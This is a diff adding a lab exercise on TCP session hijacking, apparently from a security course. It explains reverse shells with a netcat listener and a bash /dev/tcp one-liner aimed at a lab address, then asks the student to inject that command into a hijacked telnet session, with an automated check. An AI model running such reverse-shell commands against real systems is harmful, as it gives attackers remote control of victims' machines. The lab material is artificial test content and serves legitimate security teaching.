@@ -1,0 +1,25 @@
+An attacker who can inject one command wants to run many. The usual way is to set up a back door: a reverse shell, a shell on the victim that connects back to the attacker.
+
+Here is a reverse shell started by hand. On the attacker (`10.9.0.1`), listen with netcat:
+
+```
+$ nc -lnv 9090
+Listening on 0.0.0.0 9090
+```
+
+On the victim (`10.9.0.5`), run:
+
+```
+$ /bin/bash -i > /dev/tcp/10.9.0.1/9090 0<&1 2>&1
+```
+
+Netcat prints `Connection received on 10.9.0.5 ...`, and its prompt is now a shell on the victim.
+
+- `/bin/bash -i`: an interactive shell, with a prompt
+- `> /dev/tcp/10.9.0.1/9090`: its output (file descriptor 1) goes to a TCP connection to port 9090 of `10.9.0.1`
+- `0<&1`: its input (file descriptor 0) comes from the same connection
+- `2>&1`: so do its errors (file descriptor 2)
+
+In this task you have no access to the victim. Inject the reverse-shell command into a telnet session between `user1` and the victim with session hijacking, and get a reverse shell on the victim.
+
+**Check:** passes while a shell on the victim is connected to port 9090 on your machine.
